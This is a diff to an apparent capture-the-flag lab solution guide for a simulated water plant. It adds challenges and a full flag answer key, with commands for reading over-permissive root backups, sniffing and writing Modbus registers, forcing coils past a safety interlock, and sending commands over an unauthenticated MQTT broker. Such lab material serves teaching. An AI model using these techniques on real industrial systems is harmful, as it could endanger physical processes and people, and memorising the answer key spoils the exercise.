@@ -16,7 +16,7 @@ identical. Commands assume:
   no `sudo` needed), `mosquitto_sub/pub`, `curl`, and `python3` with
   `pymodbus==3.6.9`.
 
-All 14 commands below were run end‑to‑end against the live lab → **2000/2000**.
+All 19 commands below were run end‑to‑end against the live lab → **2650/2650**.
 
 ---
 
@@ -70,11 +70,25 @@ curl -s -u admin:admin http://plc:8080/ | grep -o 'OTCTF{[^}]*}'
 # OTCTF{plc_w3b_adm1n_d3faults}
 ```
 
+### 6. `jb_backup` → `OTCTF{w0rld_r34dable_r00t_b4ckup}` (150)
+Root's nightly backup job saved a PLC config under `/var/backups` but left it
+**world‑readable** (mode `644`, still owned by `root`). The `engineer` user was
+never meant to see it — classic over‑permissive backup. Enumerate what you can read.
+
+```bash
+# on the jumpbox:
+ls -l /var/backups/                                  # plc01-openplc.conf.bak  (-rw-r--r-- root)
+grep -i token /var/backups/plc01-openplc.conf.bak
+# backup_token=OTCTF{w0rld_r34dable_r00t_b4ckup}
+# hunt more broadly:
+find / -maxdepth 4 -type f -perm -o=r -user root -name '*.bak' 2>/dev/null
+```
+
 ---
 
 ## Modbus  (all against `plc:502`, unit id 1)
 
-### 6. `mb_ascii` → `OTCTF{m0dbus_h0lds_n0_s3crets}` (100)
+### 7. `mb_ascii` → `OTCTF{m0dbus_h0lds_n0_s3crets}` (100)
 Holding registers 200.. hold ASCII, two chars per register.
 
 ```bash
@@ -87,7 +101,7 @@ PY
 # OTCTF{m0dbus_h0lds_n0_s3crets}
 ```
 
-### 7. `mb_coils` → `OTCTF{b1ts_1n_the_c01l_sp4ce}` (150)
+### 8. `mb_coils` → `OTCTF{b1ts_1n_the_c01l_sp4ce}` (150)
 Coils 100.. carry one bit per coil; regroup MSB‑first into bytes.
 
 ```bash
@@ -106,7 +120,7 @@ PY
 # OTCTF{b1ts_1n_the_c01l_sp4ce}
 ```
 
-### 8. `mb_sniff` → `OTCTF{sn1ffed_fc16_1n_fl1ght}` (200)
+### 9. `mb_sniff` → `OTCTF{sn1ffed_fc16_1n_fl1ght}` (200)
 A maintenance agent writes a token to register 250 every ~12 s and clears it 0.2 s
 later, so it's invisible at rest. Capture it on the wire (tcpdump needs no `sudo`
 here — it's capability‑enabled for `engineer`).
@@ -120,7 +134,7 @@ strings /tmp/cap.pcap | grep -o 'OTCTF{[^}]*}'      # falls right out
 In Wireshark, filter `modbus` and find the **FC16 (Write Multiple Registers)** to
 reference 250 — the payload bytes are ASCII.
 
-### 9. `mb_write` → `OTCTF{unauth_wr1te_1s_1mpact}` (200)
+### 10. `mb_write` → `OTCTF{unauth_wr1te_1s_1mpact}` (200)
 A "diagnostic unlock": write the magic `0x1337` to register 300, then read the reveal
 at 301. No authentication required — that's the point.
 
@@ -137,7 +151,7 @@ PY
 # OTCTF{unauth_wr1te_1s_1mpact}
 ```
 
-### 10. `mb_safety` → `OTCTF{s4fety_1nterl0ck_bypass}` (250)
+### 11. `mb_safety` → `OTCTF{s4fety_1nterl0ck_bypass}` (250)
 Defeat the high‑level interlock (coil 11) **and** drive the raw tank to overflow.
 Enter maintenance mode (coil 10), force the raw pump (coil 12) and inlet valve
 (coil 14) on, and keep the interlock off until `PLANT_STATE` (reg 40) latches `3`
@@ -166,11 +180,31 @@ Watch it happen live on SCADA (`:8050`) — the raw tank climbs past 100 % and t
 banner turns UNSAFE. (Restart the PLC to clear the latch: `make` target or
 `docker compose restart plc_soft plantsim`.)
 
+### 12. `mb_endian` → `OTCTF{sw4p_th3_byt3s_3ndian}` (150)
+Registers 400.. hold ASCII again, but each 16‑bit word is stored **byte‑swapped**
+(little‑endian bytes). Decode it the naive big‑endian way and you get scrambled
+pairs; swap the two bytes of every register first and it reads cleanly. This is the
+single most common real‑world Modbus gotcha — vendors disagree on word/byte order.
+
+```bash
+python3 - <<'PY'
+from pymodbus.client import ModbusTcpClient
+c=ModbusTcpClient('plc',port=502); c.connect()
+regs=c.read_holding_registers(400,24,slave=1).registers
+naive   = b''.join(v.to_bytes(2,'big')    for v in regs)   # wrong order
+swapped = b''.join(v.to_bytes(2,'little') for v in regs)   # byte-swap each word
+print("naive  :", naive.split(b'\x00')[0].decode('latin1'))
+print("swapped:", swapped.split(b'\x00')[0].decode())
+PY
+# naive  : TOTC{Fwsp4t_3hb_tys33_dnai}n
+# swapped: OTCTF{sw4p_th3_byt3s_3ndian}
+```
+
 ---
 
 ## MQTT  (broker `mqtt:1883`, anonymous)
 
-### 11. `mqtt_wild` → `OTCTF{mqtt_w1ldcard_l1stener}` (100)
+### 13. `mqtt_wild` → `OTCTF{mqtt_w1ldcard_l1stener}` (100)
 Subscribe to everything; retained messages arrive immediately.
 
 ```bash
@@ -178,7 +212,7 @@ mosquitto_sub -h mqtt -t '#' -v -W 3
 # ... blauwater/plant/maintenance/notice  ... Remote diagnostic token: OTCTF{mqtt_w1ldcard_l1stener}
 ```
 
-### 12. `mqtt_creds` → `OTCTF{r3tained_s3crets_0n_bus}` (150)
+### 14. `mqtt_creds` → `OTCTF{r3tained_s3crets_0n_bus}` (150)
 A "nightly backup" job retains a JSON config blob on a corporate topic — it leaks a
 reused credential *and* a flag.
 
@@ -188,13 +222,29 @@ mosquitto_sub -h mqtt -t '#' -v -W 3 | grep backup/config
 #                                      "flag":"OTCTF{r3tained_s3crets_0n_bus}"}
 ```
 
+### 15. `mqtt_cmd` → `OTCTF{publ1sh_1s_als0_c0ntr0l}` (200)
+The broker isn't only for *reading*. A retained **readme** advertises a diagnostic
+command channel: publish a request and the plant bridge replies on a response topic.
+On an unauthenticated broker, publish access is control access.
+
+```bash
+# 1) discover the channel (retained hint):
+mosquitto_sub -h mqtt -t '#' -v -W 3 | grep diag/readme
+# blauwater/plant/diag/readme  -> publish "DIAG" or "SELFTEST" to blauwater/plant/diag/request
+
+# 2) listen on the response topic, then publish the request:
+mosquitto_sub -h mqtt -t 'blauwater/plant/diag/response' -v -W 4 &
+sleep 1; mosquitto_pub -h mqtt -t 'blauwater/plant/diag/request' -m 'DIAG'
+# blauwater/plant/diag/response OTCTF{publ1sh_1s_als0_c0ntr0l}
+```
+
 ---
 
-## Forensics & Creative  (files on the jumpbox, `/opt/engineering`)
+## Forensics & Creative
 
-### 13. `pcap` → `OTCTF{pcap_h1des_pl41n_s1ght}` (200)
-An old "incident" capture hides exfiltrated data in plain sight inside an MQTT
-PUBLISH payload.
+### 16. `pcap` → `OTCTF{pcap_h1des_pl41n_s1ght}` (200)
+An old "incident" capture on the jumpbox (`/opt/engineering`) hides exfiltrated data
+in plain sight inside an MQTT PUBLISH payload.
 
 ```bash
 # on the jumpbox:
@@ -204,13 +254,35 @@ strings /opt/engineering/capture.pcap | grep -o 'OTCTF{[^}]*}'
 # OTCTF{pcap_h1des_pl41n_s1ght}
 ```
 
-### 14. `stego` → `OTCTF{b4se64_1n_plc_b4ckup}` (150)
-A Structured‑Text backup of the PLC logic has a base64 "note to self" in a comment.
+### 17. `stego` → `OTCTF{b4se64_1n_plc_b4ckup}` (150)
+A Structured‑Text backup of the PLC logic (`/opt/engineering`) has a base64 "note to
+self" in a comment.
 
 ```bash
 grep -A1 'base64' /opt/engineering/plant_backup.st        # find the long base64 string
 echo 'T1RDVEZ7YjRzZTY0XzFuX3BsY19iNGNrdXB9' | base64 -d    # decode it
 # OTCTF{b4se64_1n_plc_b4ckup}
+```
+
+### 18. `web_source` → `OTCTF{v13w_s0urce_st1ll_w0rks}` (50)
+Back on the corporate site, the flag isn't in a header this time — it's a leftover
+developer comment in the **HTML source**. View‑source still works.
+
+```bash
+curl -s http://<HOST>:8080/ | grep -o 'OTCTF{[^}]*}'
+# <!-- staging build OTCTF{v13w_s0urce_st1ll_w0rks} | TODO(dev): strip debug comments ... -->
+```
+
+### 19. `historian` → `OTCTF{csv_h1des_a_s3cret_r0w}` (100)
+The engineer exported a trend/historian CSV to `/opt/engineering`. Almost every row
+is ordinary telemetry — but one `operator_note` cell (and a trailing comment line)
+carry a flag. Don't eyeball thousands of rows; grep it.
+
+```bash
+# on the jumpbox:
+grep -o 'OTCTF{[^}]*}' /opt/engineering/trend_export.csv
+# OTCTF{csv_h1des_a_s3cret_r0w}
+#   (appears in the operator_note column; also in the trailing "# exported by ..." comment)
 ```
 
 ---
@@ -226,7 +298,7 @@ curl -s -X POST http://<HOST>:8000/submit \
 # {"ok":true,"id":"recon","points":50,"score":50,...}
 ```
 
-All 14 → **2000 / 2000 pts, 14/14 flags**. Wrong flags return
+All 19 → **2650 / 2650 pts, 19/19 flags**. Wrong flags return
 `{"ok":false,"msg":"Not a valid flag."}`.
 
 ## Full flag table
@@ -238,13 +310,18 @@ All 14 → **2000 / 2000 pts, 14/14 flags**. Wrong flags return
 | pivot | `OTCTF{cr0ssed_the_dmz_1nto_ot}` | 150 |
 | hmi_admin | `OTCTF{hmi_d3fault_l0gin_pwn3d}` | 100 |
 | plc_admin | `OTCTF{plc_w3b_adm1n_d3faults}` | 100 |
+| jb_backup | `OTCTF{w0rld_r34dable_r00t_b4ckup}` | 150 |
 | mb_ascii | `OTCTF{m0dbus_h0lds_n0_s3crets}` | 100 |
 | mb_coils | `OTCTF{b1ts_1n_the_c01l_sp4ce}` | 150 |
 | mb_sniff | `OTCTF{sn1ffed_fc16_1n_fl1ght}` | 200 |
 | mb_write | `OTCTF{unauth_wr1te_1s_1mpact}` | 200 |
 | mb_safety | `OTCTF{s4fety_1nterl0ck_bypass}` | 250 |
+| mb_endian | `OTCTF{sw4p_th3_byt3s_3ndian}` | 150 |
 | mqtt_wild | `OTCTF{mqtt_w1ldcard_l1stener}` | 100 |
 | mqtt_creds | `OTCTF{r3tained_s3crets_0n_bus}` | 150 |
+| mqtt_cmd | `OTCTF{publ1sh_1s_als0_c0ntr0l}` | 200 |
 | pcap | `OTCTF{pcap_h1des_pl41n_s1ght}` | 200 |
 | stego | `OTCTF{b4se64_1n_plc_b4ckup}` | 150 |
-| | **Total** | **2000** |
+| web_source | `OTCTF{v13w_s0urce_st1ll_w0rks}` | 50 |
+| historian | `OTCTF{csv_h1des_a_s3cret_r0w}` | 100 |
+| | **Total** | **2650** |
